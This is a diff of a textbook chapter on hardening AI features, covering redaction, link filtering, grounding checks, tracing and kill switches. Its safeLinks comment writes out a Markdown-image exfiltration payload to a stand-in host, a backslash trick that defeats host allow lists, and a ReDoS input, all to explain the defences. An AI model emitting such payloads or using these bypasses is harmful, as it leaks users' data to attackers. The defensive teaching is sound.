+- **Free:** [Presidio](https://presidio.dataprivacystack.org/), for finding personal data with models as well as patterns; OpenTelemetry's [GenAI semantic conventions](https://github.com/open-telemetry/semantic-conventions-genai) and their [client inference page](https://github.com/open-telemetry/semantic-conventions-genai/blob/main/docs/gen-ai/client-inference.md). For flags, the [activation strategies](https://docs.getunleash.io/concepts/activation-strategies) of Unleash, a feature-flag platform, and the [OpenFeature specification](https://openfeature.dev/specification/), one API for any vendor's flags. Chrome's [Get started with built-in AI](https://developer.chrome.com/docs/ai/get-started) and [Best practices to render streamed LLM responses](https://developer.chrome.com/docs/ai/render-llm-responses); Google's [People + AI Guidebook](https://pair.withgoogle.com/guidebook/) and [Hybrid model routing with Gemma 4 and Gemini](https://gemma.ai/deployment/hybrid-routing/).
 - **Kaggle:** the [5-Day AI Agents Intensive Course with Google](https://www.kaggle.com/learn-guide/5-day-agents), a free course from Google on AI agents.
 - **AlgoMaster**, with Premium: AI Engineering's [Monitoring and Observability](https://algomaster.io/learn/ai-engineering/monitoring-and-observability) and [Handling Production Incidents](https://algomaster.io/learn/ai-engineering/handling-production-incidents); System Design's [Feature Flags](https://algomaster.io/learn/system-design/feature-flags) and [Canary Releases](https://algomaster.io/learn/system-design/canary-releases).
 
@@ -245,8 +245,9 @@ Write `redact` and `createRestorer` in `ship/redact.mjs`:
 // Replaces each piece of personal data in text with a placeholder, [TYPE_n], numbered per type in
 // order of first appearance: the same value always gets the same placeholder (email addresses compared
 // without case, as mail servers compare their domains), so the model can still tell that two mentions
-// are one address; the placeholder brings back the first spelling. Finds every match of every kind (a
-// kind with a check keeps only the matches that pass it), then drops any match that overlaps one found
+// are one address; the placeholder brings back the first spelling. Finds every match of every kind in
+// plainShape(text) (a kind with a check keeps only the matches that pass it), and takes the values from
+// text itself, at the same places. Then drops any match that overlaps one found
 // by an earlier kind, or, within a kind, an earlier match. Returns { text, entities }, entities a list
 // of { placeholder, type, value }, in placeholder order.
 //
@@ -297,16 +298,23 @@ export function screen(text, { threshold = 1 } = {}) {
 // Removes from an answer every Markdown image, and every link whose host isn't one of allowedHosts:
 // a model talked into writing ![x](https://evil.example/?d=<your data>) leaks the data the moment a
 // browser renders it. A host is allowed only when the URL's hostname is exactly one on the list (so
-// notes.example.evil.example and evilnotes.example are not notes.example). In three passes:
+// notes.example.evil.example and evilnotes.example are not notes.example), and never when the URL holds a
+// backslash: Markdown reads https://notes.example\@evil.example/ as an escaped @, which makes
+// notes.example a user name on evil.example, while new URL() reads the backslash as a slash. In three
+// passes:
 // 1. every image ![alt](url ...) is removed, leaving nothing;
 // 2. every link [text](url ...) to a host not allowed becomes its text;
 // 3. every bare URL to a host not allowed, anywhere (after a space, a quote, a bracket or an =), becomes
-//    "[link removed]", the punctuation after it kept: http:// or https:// in any case (HTTPS://), www.
-//    (renderers make it a link), and // before a host with a dot in it (<img src=//evil.example/x>
-//    loads over the page's own scheme); a URL ends before a space, a bracket, < or >.
-// A link's or image's URL ends at the first space (a title may follow it). Returns { text, removed },
-// removed the URLs taken out: the images', then the links', then the bare ones, each in the order they
-// appear.
+//    "[link removed]", the punctuation after it kept: http: or https: in any case (HTTPS://), www.
+//    (renderers make it a link), and two or more slashes or backslashes in a row before anything but a
+//    space (<img src=//203.0.113.7/x> loads over the page's own scheme); a URL ends before a space, a
+//    bracket, < or >.
+// An alt text or a link's text may hold one level of brackets, as in ![a [b] c](url). A link's or image's
+// URL ends at the first space (a title may follow it). Returns { text, removed }, removed the URLs taken
+// out: the images', then the links', then the bare ones, each in the order they appear.
+// The answer is untrusted, so the time must stay in milliseconds on any 4,000 characters: a pattern with
+// two repeats in a row that can match the same characters, such as [^)\s]+[^)]*, tries every way to
+// share them out before it gives up, and '[a](' repeated 1,000 times then holds the server for seconds.
 //
 // TODO (Step 2).
 export function safeLinks(answer, { allowedHosts = [] } = {}) {
@@ -324,15 +332,15 @@ Write `checkGrounding` in `ship/grounding.mjs`:
 
 ```js
 // Checks each sentence of an answer written from `sources` (each { title, text }, numbered from 1):
-// - a sentence that says the sources don't cover the question (REFUSAL_PATTERN) needs no citation,
-//   as long as it says nothing else: no number, no second clause (SECOND_CLAUSE: "The note doesn't
+// - a sentence that says the notes don't cover the question (REFUSAL_PATTERN) needs no citation, as
+//   long as it says nothing else: no number, no second clause (SECOND_CLAUSE: "The note doesn't
 //   say, but it renews in 2030" and "The note doesn't cover it, so you can cancel" are checked), and
 //   at most 3 content words besides the refusal's own (what it doesn't cover: "a venue", "the price
 //   of the plan");
-// - a line that only introduces what follows needs none: it ends with a colon, isn't the answer's
-//   last sentence, and has no number and at most 3 content words ("Here are the dates:");
+// - a line that only introduces what follows (LEAD_IN) needs none, if it isn't the answer's last
+//   sentence, and has no number and at most 3 content words ("Here are the dates:");
 // - any other sentence must cite at least one source that exists (Chapter 43's checkCitations); at
-//   least minOverlap of its content words (contentWords, after its citations are removed) must appear
+//   least minOverlap of its content words (contentWords, after its CITATIONS are removed) must appear
 //   among the content words of the sources it cites, taken together; and every number in it
 //   (numbersIn, citations removed) must appear among those sources' numbers: numbers are the facts a
 //   model most often gets wrong, and one wrong number changes little else. A sentence with no content
@@ -435,6 +443,10 @@ Write `tracedModel` in `ship/traced.mjs`:
 // a chat.
 export const operationOf = (provider) => (provider === 'gemini' ? 'generate_content' : 'chat');
 
+// The histograms' bucket boundaries, in seconds. OpenTelemetry's defaults are made for milliseconds (5,
+// 10, 25, ... 10,000), so without these nearly every model call would land in the first bucket or two.
+export const SECONDS_BUCKETS = [0.01, 0.025, 0.05, 0.1, 0.25, 0.5, 1, 2.5, 5, 10, 30, 60];
+
 // Wraps an adapter: the same { provider, name, price, stream }, whose stream records one span, named
 // "<operation> <model name>", of kind CLIENT, with gen_ai.operation.name (operationOf), gen_ai.provider.name
 // (PROVIDERS[provider], or the provider itself), gen_ai.request.model, gen_ai.request.stream true and
@@ -449,13 +461,16 @@ export const operationOf = (provider) => (provider === 'gemini' ? 'generate_cont
 // recordException, status ERROR, and it's rethrown.
 // A call the caller stopped (options.signal aborted, or the consumer stopped reading early, as when the
 // browser leaves) is no error: gen_ai.response.finish_reasons ['interrupted'], app.cancelled true, the
-// status unset, and an abort's error rethrown.
+// status unset, and an abort's error rethrown. But when the signal's reason says the model was too slow
+// (its code is 'timeout', openStream's, or 'stalled', pipeEvents'), it is an error, as above, with that
+// code.
 // Whatever happens, the span ends once.
 // With a meter, the metrics, each with gen_ai.operation.name, gen_ai.provider.name and
 // gen_ai.request.model:
 // - the histogram gen_ai.client.inference.duration (seconds), for every call, with error.type too
 //   when it failed;
-// - the histogram gen_ai.client.inference.time_to_first_chunk (seconds), when text arrived;
+// - the histogram gen_ai.client.inference.time_to_first_chunk (seconds), when text arrived; both with
+//   advice: { explicitBucketBoundaries: SECONDS_BUCKETS };
 // - the counters gen_ai.client.inference.usage.input_tokens and .output_tokens (thinking included), at
 //   the done event, each with gen_ai.token.modality 'text', and only a count above 0 (the conventions
 //   ask for strictly positive values).
@@ -535,7 +550,7 @@ Then write the design for an AI feature in your own product, at work, from `labs
 ## Break it
 
 1. **Redact for every link.** In the chain's `open`, redact the prompt whatever the link. The test fails with `the local model answers, with nothing redacted: nothing leaves the machine`: the local model now sees `[EMAIL_1]`, and answers worse, to protect data that never left.
-2. **Restore piece by piece.** In `createRestorer`, drop the line that holds back an unfinished `[`. Three tests fail. The restorer's fails with `a placeholder split across pieces is held back until it is whole`: the user would see `[EMA` and `IL_1]` instead of the address. The route's fallback test fails with `the user sees it, restored, even split across tokens`, because the answer still says `[EMAIL_1]`. And `restoring`'s fails with `the first event is what can be shown yet`.
+2. **Restore piece by piece.** In `createRestorer`, drop the line that holds back an unfinished `[`. Three tests fail. The restorer's fails with `a placeholder split across pieces is held back until it is whole`: the user would see `[EMA` and `IL_1]` instead of the address. The route's fallback test fails with `the user sees it, restored, even split across tokens`, because the answer still says `[EMAIL_1]`. And the test of `restoring`, the route's wrapper that passes each token through your restorer, fails with `the first event is what can be shown yet`.
 3. **Allow before the kill switch.** In `decide`, check the allow list before `enabled`. The test fails with `the kill switch beats everything` and `true !== false`: in an incident, the people most likely to be testing the feature, your team, keep it on after you pulled the switch.
 4. **End the span after the loop.** In `tracedModel`, move `span.end()` out of the `finally`, after the loop. The test fails with `a call that fails still ends its span` and `1 !== 2`: a failed call's span never ends, so it never reaches the trace, and the calls you most need to see are the ones missing.
 
@@ -583,7 +598,7 @@ They hold users' notes and questions, and traces are read by everyone who debugs
 
 ## Hard problems
 
-**1. Names and places.** Patterns can't find names. Add a second redaction pass with a named-entity model, such as a small token-classification model run in Node by transformers.js (Chapter 43 runs its cross-encoder that way), or Microsoft's Presidio as a service. Done when a note's person names and street addresses become placeholders too, and your write-up gives how many of 20 test sentences each pass caught.
+**1. Names and places.** Patterns can't find names. Add a second redaction pass with a named-entity model, such as a small token-classification model (one that labels each token as part of a name, part of a place, or neither) run in Node by transformers.js (Chapter 43 runs its cross-encoder that way), or Microsoft's Presidio as a service. Done when a note's person names and street addresses become placeholders too, and your write-up gives how many of 20 test sentences each pass caught.
 
 <details><summary>Answer</summary>
 
@@ -591,11 +606,11 @@ A named-entity model reads words in context, so it finds "Priya" and "12 Elm Str
 
 </details>
 
-**2. A trained screen.** Replace the patterns with a classifier trained to spot injections, such as a small prompt-injection model from Hugging Face run by transformers.js. Done when your write-up compares its flags on this book and on the agent fixture's injected note with the patterns'.
+**2. A trained screen.** Replace the patterns with a classifier trained to spot injections, such as a small prompt-injection model from Hugging Face run by transformers.js. Done when your write-up compares its flags with the patterns', on this book and on the injected note in Chapter 46's `agent/fixture.json`.
 
 <details><summary>Answer</summary>
 
-Expect fewer false alarms on prose that discusses injection, and better recall on rephrased attacks, but not perfect recall: a classifier is a model too, and can be fooled. Run it on every passage if its latency allows (it adds a model call per passage): running it only on the passages the patterns flagged cuts false alarms, but finds no attack the patterns missed. Keep the structural guards either way.
+Expect fewer false alarms on prose that discusses injection, and more of the rephrased attacks caught, though not all: a classifier is a model too, and can be fooled. Run it on every passage if its latency allows (it adds a model call per passage): running it only on the passages the patterns flagged cuts false alarms, but finds no attack the patterns missed. Keep the structural guards either way.
 
 </details>
 
